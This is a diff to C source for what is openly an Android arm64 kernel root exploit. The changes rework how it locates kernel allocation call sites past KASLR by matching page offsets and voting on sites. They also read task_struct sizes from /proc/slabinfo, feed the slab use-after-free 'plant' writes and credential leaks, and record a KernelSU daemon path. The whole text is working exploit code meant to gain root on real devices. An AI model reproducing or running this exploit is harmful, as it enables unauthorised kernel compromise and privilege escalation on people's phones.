@@ -150,9 +150,14 @@ struct target_profile
     unsigned int slab_order;
     unsigned long slab_size;
     unsigned long long static_timer_site;
+    /* Legacy 21-bit tail of timer_site (derived in load_conf, kept so an old
+     * conf loads identically).  No scan matches it: the runtime filter is the
+     * page offset, see SITE_PAGE_OFF. */
     unsigned long long timer_site_low21;
     unsigned long long selinux_state_static;
     unsigned long long panic_on_warn_static;
+    /* Still the 21-bit tail (conf key and F6 bound); scan_task_allocs()
+     * compares its page offset, which survives the KASLR slide. */
     unsigned long long copy_process_low21;
     unsigned long long root_user_static;
     unsigned long long init_user_ns_static;
@@ -218,10 +223,15 @@ static char g_kernel[256] = "unknown";
 #define LINEAR_MAX (g_tgt->linear_max)
 #define SOCKBUF SLAB_SIZE
 #define STATIC_TIMER_SITE (g_tgt->static_timer_site)
-#define TIMER_SITE_LOW21 (g_tgt->timer_site_low21)
+/* The arm64 KASLR slide's low 21 bits follow the physical load address
+ * (MIN_KIMG_ALIGN in map_kernel.c), so only the page offset (low 12 bits; a
+ * 4K kernel's tail 21 bits are not invariant) and the allocation size are
+ * stable at runtime.  timer_site_low21 stays for conf compatibility. */
+#define SITE_PAGE_OFF (STATIC_TIMER_SITE & 0xfffULL)
 #define SELINUX_STATE_STATIC (g_tgt->selinux_state_static)
 #define PANIC_ON_WARN_STATIC (g_tgt->panic_on_warn_static)
 #define COPY_PROCESS_LOW21 (g_tgt->copy_process_low21)
+#define COPY_PROCESS_PAGE_OFF (COPY_PROCESS_LOW21 & 0xfffULL)
 #define ROOT_USER_STATIC (g_tgt->root_user_static)
 #define INIT_USER_NS_STATIC (g_tgt->init_user_ns_static)
 #define INIT_UCOUNTS_STATIC (g_tgt->init_ucounts_static)
@@ -511,6 +521,14 @@ static int load_conf(const char *path)
     }
     if (!g_cfg.cred_size)
         g_cfg.cred_size = g_cfg.cred_req;
+    /*
+     * Legacy: no profile writes this key any more.  The scan matches the page
+     * offset (STATIC_TIMER_SITE & 0xfff), which survives the KASLR slide; the
+     * low 21 bits do not, because arm64 6.18 takes the slide's bottom 21 bits
+     * from the image's physical load address (`pa_base % MIN_KIMG_ALIGN` in
+     * arch/arm64/kernel/pi/map_kernel.c).  Keep the field derived so an old
+     * conf carrying it still loads identically.
+     */
     g_cfg.timer_site_low21 = g_cfg.static_timer_site & 0x1fffffULL;
 
     /*
@@ -597,9 +615,8 @@ static int load_conf(const char *path)
     /*
      * Structural sanity that keeps a coherent plant possible at all.  These
      * are fatal under --force too: a slab that is not page_size << slab_order
-     * or a timer_site that cannot be expressed in the 21 bits the filter
-     * compares cannot be "tried anyway" - the run would either never match
-     * its own anchor or write outside the object it just freed.
+     * cannot be "tried anyway" - the run would write outside the object it
+     * just freed.
      */
     if (g_force)
     {
@@ -610,14 +627,6 @@ static int load_conf(const char *path)
                     " slab_order %u; this profile cannot describe a slab,"
                     " refusing\n", g_cfg.slab_size,
                     (unsigned long)g_cfg.page_size, g_cfg.slab_order);
-            return -1;
-        }
-        if (g_cfg.timer_site_low21 !=
-            (g_cfg.static_timer_site & 0x1fffffULL))
-        {
-            fprintf(stderr, "[-] --force: timer_site %#llx is inconsistent"
-                    " with itself, refusing\n",
-                    (unsigned long long)g_cfg.static_timer_site);
             return -1;
         }
     }
@@ -656,12 +665,15 @@ static int selfcheck_profile(void)
     CHECK(ss == ((unsigned long long)PAGE << SLAB_ORDER),
           "slab_size %#llx == page_size << slab_order (%#llx)",
           ss, (unsigned long long)PAGE << SLAB_ORDER);
-    CHECK(TIMER_SITE_LOW21 == (STATIC_TIMER_SITE & 0x1fffffULL),
-          "timer_site_low21 %#llx == timer_site & 0x1fffff",
-          (unsigned long long)TIMER_SITE_LOW21);
+    CHECK(STATIC_TIMER_SITE && (STATIC_TIMER_SITE & 3) == 0,
+          "timer_site %#llx is a 4-byte-aligned text address",
+          (unsigned long long)STATIC_TIMER_SITE);
     CHECK(COPY_PROCESS_LOW21 && COPY_PROCESS_LOW21 < 0x200000ULL,
           "copy_process_low21 %#llx fits in 21 bits",
           (unsigned long long)COPY_PROCESS_LOW21);
+    logf("[selfcheck] info runtime site match: page offset timer=%#llx "
+         "copy_process=%#llx (the 21-bit tail follows KASLR)\n",
+         SITE_PAGE_OFF, COPY_PROCESS_PAGE_OFF);
     CHECK(CRED_UID_OFF == 4 || CRED_UID_OFF == 8,
           "cred_uid_off %#llx is the cred.usage width (4 or 8)",
           (unsigned long long)CRED_UID_OFF);
@@ -1235,13 +1247,151 @@ static int is_kernel_ptr(unsigned long long v)
     return (v >> 48) == 0xffffULL;
 }
 
+/* The posix_timers_cache allocation: == TIMER_ALLOC on both sides. */
+static int timer_size_ok(unsigned long long req, unsigned long long alloc)
+{
+    return req == TIMER_ALLOC && alloc == TIMER_ALLOC;
+}
+
+/*
+ * Object size of task_struct_cachep as /proc/slabinfo reports it, 0 when
+ * that file is unreadable.  The profile's task_alloc_bytes is derived from
+ * the factory Image, but what the running kernel asks for can differ: the
+ * vendor extension comes from the `android_arch_task_struct_size` boot
+ * parameter, which is a firmware fact and need not be in effect even when
+ * the kernel compiles the hook in.  `klimt` on OS4 is exactly that case --
+ * the shared profile says 0x14c0 (Xiaomi's 512-byte extension), the phone
+ * boots without the parameter and allocates 0x12c0.  slabinfo states the
+ * runtime answer, so the scan accepts it instead of guessing which
+ * extension is baked into the conf.
+ */
+static unsigned long long g_task_alloc_runtime;
+
+/*
+ * Read task_struct_cachep's object size from /proc/slabinfo.  Columns are
+ * name active num objsize objperslab pagesperslab, so the fourth field is
+ * the size SLUB allocates; bytes_req is either that or the size rounded up
+ * to it, and the scanner accepts both.
+ */
+static unsigned long long slabinfo_task_struct_size(void)
+{
+    FILE *f = fopen("/proc/slabinfo", "r");
+    char line[256];
+    unsigned long long r = 0;
+
+    if (!f)
+        return 0;
+    while (fgets(line, sizeof(line), f))
+    {
+        char name[64];
+        unsigned long active = 0, total = 0, objsize = 0;
+
+        if (strncmp(line, "task_struct ", 12))
+            continue;
+        if (sscanf(line, "%63s %lu %lu %lu", name, &active, &total,
+                   &objsize) == 4 && objsize >= 0x1000 && objsize <= 0x4000)
+            r = objsize;
+        break;
+    }
+    fclose(f);
+    return r;
+}
+
+/*
+ * The task-struct allocation size.  Accept the profile value, the sizes it
+ * can turn into through the vendor extension, and -- authoritatively --
+ * whatever task_struct_cachep is really serving on this boot.
+ */
+static int task_size_ok(unsigned long long req, unsigned long long alloc)
+{
+    if (g_task_alloc_runtime &&
+        (req == g_task_alloc_runtime || alloc == g_task_alloc_runtime))
+        return 1;
+    return req == TASK_ALLOC_BYTES || alloc == TASK_ALLOC_BYTES ||
+           req == TASK_ALLOC_BYTES + 0x310 ||
+           alloc == TASK_ALLOC_BYTES + 0x310 ||
+           req == 0x1640 || alloc == 0x1640;
+}
+
+/*
+ * Which exact call site this trace's matching allocations came from.
+ *
+ * The KASLR slide's low 21 bits follow the image's physical load address on
+ * 6.18 arm64 (MIN_KIMG_ALIGN in arch/arm64/kernel/pi/map_kernel.c), so the
+ * scan can only compare the page offset plus the object size.  Two different
+ * functions can still share both; this vote rejects that by returning the one
+ * site the trace actually used, and 0 when there is no match or the top two
+ * sites tie (an ambiguous trace must not be guessed: the plant would write to
+ * an object that is not the victim).  The timer burst and the child's own
+ * `fork` dominate their own traces by construction, so the real site wins.
+ */
+static unsigned long long vote_site(const unsigned char *b, size_t n, int pid,
+                                    unsigned long long page_off,
+                                    int (*size_ok)(unsigned long long,
+                                                   unsigned long long))
+{
+    enum { MAXC = 8 };
+    unsigned long long cand[MAXC], cnt[MAXC], other = 0;
+    int nc = 0, best = -1;
+
+    for (size_t i = 8; i + 40 <= n; i += 4)
+    {
+        unsigned long long site, ptr, req, alloc;
+        int k;
+
+        if (u32(b, i - 4) != (unsigned)pid)
+            continue;
+        site = u64(b, i);
+        if ((site & 0xfffULL) != page_off || !is_kernel_ptr(site))
+            continue;
+        ptr = u64(b, i + 8);
+        req = u64(b, i + ALLOC_REQ_OFF);
+        alloc = u64(b, i + ALLOC_REQ_OFF + 8);
+        if (!is_kernel_ptr(ptr) || !size_ok(req, alloc))
+            continue;
+        for (k = 0; k < nc; k++)
+            if (cand[k] == site)
+            {
+                cnt[k]++;
+                break;
+            }
+        if (k == nc)
+        {
+            if (nc < MAXC)
+            {
+                cand[nc] = site;
+                cnt[nc] = 1;
+                nc++;
+            }
+            else
+                other++;
+        }
+    }
+    for (int k = 0; k < nc; k++)
+        if (best < 0 || cnt[k] > cnt[best])
+            best = k;
+    if (best < 0)
+        return 0;
+    /* A tie, including one against a site that overflowed MAXC, is not a
+     * vote: guessing would point the plant at the wrong object. */
+    if (other >= cnt[best])
+        return 0;
+    for (int k = 0; k < nc; k++)
+        if (k != best && cnt[k] == cnt[best])
+            return 0;
+    return cand[best];
+}
+
 /*
  * Pair each timer slab with the page_alloc that created it.  The
  * trace stream is in time order, so the page_alloc immediately preceding a
  * slab's first object is that slab's page.  This yields the victim pfn
- * without depending on a voted linear-map base.
+ * without depending on a voted linear-map base.  `site` is the exact call
+ * site scan_timer_allocs() resolved; matching it (not just the page offset)
+ * keeps a same-offset call site out of the pairing.
  */
 static int pair_slab_pfn(const unsigned char *b, size_t n, int pid,
+                         unsigned long long site,
                          unsigned long long vslab,
                          unsigned long long *out_pfn)
 {
@@ -1264,7 +1414,7 @@ static int pair_slab_pfn(const unsigned char *b, size_t n, int pid,
             }
             continue;
         }
-        if ((u64(b, i) & 0x1fffffULL) != TIMER_SITE_LOW21 ||
+        if (u64(b, i) != site ||
             u64(b, i + ALLOC_REQ_OFF) != TIMER_ALLOC ||
             u64(b, i + ALLOC_REQ_OFF + 8) != TIMER_ALLOC)
             continue;
@@ -1285,6 +1435,17 @@ static int pair_slab_pfn(const unsigned char *b, size_t n, int pid,
 }
 
 /*
+ * The exact `posix_timers_cache` call site this trace used.  The page offset
+ * and the object size identify it (the low 21 bits follow the KASLR slide on
+ * 6.18), and vote_site() refuses to pick when two sites still tie.
+ */
+static unsigned long long timer_site_now(const unsigned char *b, size_t n,
+                                         int pid)
+{
+    return vote_site(b, n, pid, SITE_PAGE_OFF, timer_size_ok);
+}
+
+/*
  * Raw ftrace field layout (per-boot ids have no readable metadata):
  *   kmem_cache_alloc: [i-4] pid, [i] site, [i+8] ptr, [i+16] req, [i+24] alloc
  *   mm_page_alloc/free: [i-8] type, [i-4] pid, [i] pfn, [i+8] order
@@ -1294,7 +1455,10 @@ static int scan_timer_allocs(const unsigned char *b, size_t n, int pid,
                              unsigned long long *first_site)
 {
     int cnt = 0;
+    unsigned long long want = timer_site_now(b, n, pid);
 
+    if (!want)
+        return 0;
     for (size_t i = 8; i + 40 <= n; i += 4)
     {
         unsigned long long site, ptr;
@@ -1302,7 +1466,7 @@ static int scan_timer_allocs(const unsigned char *b, size_t n, int pid,
         if (u32(b, i - 4) != (unsigned)pid)
             continue;
         site = u64(b, i);
-        if ((site & 0x1fffffULL) != TIMER_SITE_LOW21)
+        if (site != want)
             continue;
         ptr = u64(b, i + 8);
         if (u64(b, i + ALLOC_REQ_OFF) != TIMER_ALLOC ||
@@ -1320,20 +1484,24 @@ static int scan_timer_allocs(const unsigned char *b, size_t n, int pid,
 /*
  * What a failed timer scan actually saw.
  *
- * scan_timer_allocs() rejects every record whose call_site low21 differs from
- * the profile.  That is the right call for the exploit itself, because the
- * same value is the slide anchor, but it leaves a device with the right slab
- * geometry and a different kernel text with nothing but `site=0 count=0`.
- * This second pass drops the site filter so the log can tell the three cases
- * apart: the event never recorded, the object size is different, or the
- * profile call site is wrong (and then which call sites the kernel did use).
+ * scan_timer_allocs() rejects every record whose call_site page offset
+ * (low 12 bits) differs from the profile's.  That offset is invariant under
+ * the KASLR slide, unlike the low 21 bits: since 6.18 arm64 takes the slide's
+ * low 21 bits from the image's physical load address (`pa_base % MIN_KIMG_ALIGN`
+ * in map_kernel.c), so only the page offset survives every boot.  That is the
+ * right call for the exploit itself, because the same value is the slide
+ * anchor, but it leaves a device with the right slab geometry and a different
+ * kernel text with nothing but `site=0 count=0`.  This second pass drops the
+ * site filter so the log can tell the three cases apart: the event never
+ * recorded, the object size is different, or the profile call site is wrong
+ * (and then which call sites the kernel did use).
  */
 static void explain_timer_scan(const unsigned char *b, size_t n, int pid)
 {
     enum { MAXK = 64 };
     unsigned long long key[MAXK];
     int cnt[MAXK];
-    int nk = 0, total = 0, sized = 0;
+    int nk = 0, total = 0, sized = 0, same_off = 0, off_sites = 0;
 
     for (size_t i = 8; i + 40 <= n; i += 4)
     {
@@ -1367,6 +1535,15 @@ static void explain_timer_scan(const unsigned char *b, size_t n, int pid)
         }
     next:;
     }
+    /* The sized records that share the profile's page offset.  When that is
+     * not zero the site is right and the vote failed on a collision, which is
+     * a different fix from re-deriving timer_site. */
+    for (int k = 0; k < nk; k++)
+        if ((key[k] & 0xfffULL) == SITE_PAGE_OFF)
+        {
+            same_off += cnt[k];
+            off_sites++;
+        }
 
     if (!total)
     {
@@ -1383,10 +1560,22 @@ static void explain_timer_scan(const unsigned char *b, size_t n, int pid)
              (unsigned long long)TIMER_ALLOC);
         return;
     }
-    logf("[-] %d of %d kmem_cache_alloc records are %#llx-byte slab "
-         "allocations, but no call_site has low21 %#llx (conf timer_site="
-         "%#llx)\n", sized, total, (unsigned long long)TIMER_ALLOC,
-         TIMER_SITE_LOW21, STATIC_TIMER_SITE);
+    if (same_off)
+    {
+        logf("[-] %d %#llx-byte records do use page offset %#llx, but they "
+             "come from %d distinct call_sites with no clear majority; the "
+             "profile's timer_site shares its page offset and size with "
+             "another allocation site in this image\n", same_off,
+             (unsigned long long)TIMER_ALLOC, SITE_PAGE_OFF, off_sites);
+    }
+    else
+    {
+        logf("[-] %d of %d kmem_cache_alloc records are %#llx-byte slab "
+             "allocations, but no call_site has page offset %#llx (conf "
+             "timer_site=%#llx)\n", sized, total,
+             (unsigned long long)TIMER_ALLOC, SITE_PAGE_OFF,
+             STATIC_TIMER_SITE);
+    }
     for (int k = 0; k < nk && k < 4; k++)
     {
         int best = -1;
@@ -1396,12 +1585,17 @@ static void explain_timer_scan(const unsigned char *b, size_t n, int pid)
                 best = j;
         if (best < 0)
             break;
-        logf("[-]   observed call_site=%#llx low21=%#llx count=%d\n", key[best],
-             key[best] & 0x1fffffULL, cnt[best]);
+        logf("[-]   observed call_site=%#llx offset=%#llx count=%d\n", key[best],
+             key[best] & 0xfffULL, cnt[best]);
         cnt[best] = -1;
     }
-    logf("[-] this kernel's text layout differs from the profile's; timer_site "
-         "must be re-derived from this device's boot.img\n");
+    if (same_off)
+        logf("[-] confirm timer_site against the trace at F9 and check for a "
+             "second same-size allocation at that page offset; do not widen "
+             "the match\n");
+    else
+        logf("[-] this kernel's text layout differs from the profile's; "
+             "timer_site must be re-derived from this device's boot.img\n");
 }
 
 static int scan_cred_allocs(const unsigned char *b, size_t n, int pid,
@@ -1437,7 +1631,11 @@ static int scan_task_allocs(const unsigned char *b, size_t n, int pid,
                             unsigned long long *out)
 {
     int found = 0;
+    unsigned long long want = vote_site(b, n, pid, COPY_PROCESS_PAGE_OFF,
+                                        task_size_ok);
 
+    if (!want)
+        return 0;
     for (size_t i = 8; i + 40 <= n; i += 4)
     {
         unsigned long long site, ptr, req, alloc;
@@ -1445,28 +1643,12 @@ static int scan_task_allocs(const unsigned char *b, size_t n, int pid,
         if (u32(b, i - 4) != (unsigned)pid)
             continue;
         site = u64(b, i);
-        if ((site & 0x1fffffULL) != COPY_PROCESS_LOW21)
+        if (site != want)
             continue;
         ptr = u64(b, i + 8);
         req = u64(b, i + ALLOC_REQ_OFF);
         alloc = u64(b, i + ALLOC_REQ_OFF + 8);
-        if (!is_kernel_ptr(ptr))
-            continue;
-        /*
-         * task_alloc_bytes is the factory-Image value (BTF sizeof(task_struct)
-         * + dup_task_struct padding); the scanner also takes the sizes that
-         * real firmware asks for.  task_struct_cachep rounds 0x1440 to 0x1640
-         * on the 6.12 blazer build, and the November 2026 6.1 firmware boots
-         * with android_arch_task_struct_size=784 on the cmdline (verified on
-         * the lynx device: dup_task_struct records bytes_req=5584 = 0x12c0 +
-         * 0x310, slabinfo object_size 5632), so the vendor extension shifts
-         * the request by 0x310.  QEMU, which boots the Image without the
-         * parameter, still matches 0x12c0.
-         */
-        if (req != TASK_ALLOC_BYTES && alloc != TASK_ALLOC_BYTES &&
-            req != TASK_ALLOC_BYTES + 0x310 &&
-            alloc != TASK_ALLOC_BYTES + 0x310 &&
-            req != 0x1640 && alloc != 0x1640)
+        if (!is_kernel_ptr(ptr) || !task_size_ok(req, alloc))
             continue;
         *out = ptr;
         found++;
@@ -2596,6 +2778,11 @@ static void write_ksu_script(void)
         "  echo KSU_MISSING\n"
         "  exit 1\n"
         "fi\n"
+        /* Record the path for the app: right after a late load the manager
+         * has not installed /system/bin/su yet, and su is what makes
+         * /data/adb readable, so probing for ksud afterwards finds nothing.
+         * This path was executable from this stage, so it is used as-is. */
+        "echo \"$KSUD\" > /data/local/tmp/ksud_path 2>/dev/null\n"
         "KSUVER=$(\"$KSUD\" --version 2>&1 | head -n1)\n"
         "echo \"[ksu] manager=$PKG ksud=$KSUD version=$KSUVER\"\n"
         "loaded() { grep -q '^kernelsu ' /proc/modules; }\n"
@@ -3218,7 +3405,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
     {
         unsigned long long bpfn = 0;
 
-        if (pair_slab_pfn(raw, (size_t)n, etid, vslab, &bpfn))
+        if (pair_slab_pfn(raw, (size_t)n, etid, site0, vslab, &bpfn))
         {
             logf("[+] plant%d pair pfn=%#llx base_vote=%#llx pair_base=%#llx "
                  "agree=%d\n", tag, bpfn, g_base,
@@ -3650,7 +3837,7 @@ static void run_probe(unsigned char *raw)
                  "mod264=%llu mod256=%llu\n", V, V & SLAB_OFF_MASK,
                  (V & SLAB_OFF_MASK) + TIMER_NODE_OFF, (V & SLAB_OFF_MASK) + TIMER_NODE_OFF + 0x18,
                  (V & SLAB_OFF_MASK) % 264, (V & SLAB_OFF_MASK) % 256);
-            if (pair_slab_pfn(raw, (size_t)n, etid, vslab, &pfn))
+            if (pair_slab_pfn(raw, (size_t)n, etid, site0, vslab, &pfn))
                 logf("[probe] pair pfn=%#llx pair_base=%#llx agree=%d\n",
                      pfn, vslab - (pfn << PAGE_SHIFT),
                      (vslab - (pfn << PAGE_SHIFT)) == base);
@@ -3760,9 +3947,9 @@ static unsigned long long leak_cred(unsigned char *raw,
                 read(st[0], &hello, sizeof(hello)) == sizeof(hello) &&
                 hello == CHILD_HELLO)
             {
-                logf("[cred] attempt=%d child=%d R=%#llx site_low=%#llx "
+                logf("[cred] attempt=%d child=%d R=%#llx site_off=%#llx "
                      "recs=%d task=%#llx task_recs=%d\n",
-                     attempt, p, R, site & 0x1fffff, c, task, tc);
+                     attempt, p, R, site & 0xfffULL, c, task, tc);
                 *out_pid = p;
                 *out_go = go[1];
                 *out_st = st[0];
@@ -4188,6 +4375,20 @@ int main(int argc, char **argv)
     }
     logf("[+] device=%s kernel=%s pagesize=%ld profile=%s conf=%s\n",
          g_device, g_kernel, sysconf(_SC_PAGESIZE), g_tgt->name, conf_path);
+    /*
+     * The conf's task_alloc_bytes describes the factory Image; the running
+     * kernel's task_struct_cachep is the authority, because the vendor
+     * extension comes from a boot parameter that a firmware may or may not
+     * set.  Read it once, before any scan uses it.
+     */
+    g_task_alloc_runtime = slabinfo_task_struct_size();
+    if (g_task_alloc_runtime && g_task_alloc_runtime != TASK_ALLOC_BYTES)
+        logf("[+] task_struct cache object=%#llx differs from conf "
+             "task_alloc_bytes=%#llx; scanning for the runtime size\n",
+             g_task_alloc_runtime, (unsigned long long)TASK_ALLOC_BYTES);
+    else if (!g_task_alloc_runtime)
+        logf("[!] task_struct not in slabinfo; task scan limited to the "
+             "conf's size\n");
     if (g_force)
     {
         logf("[!] FORCE MODE: profile gates are logged, not enforced.\n");
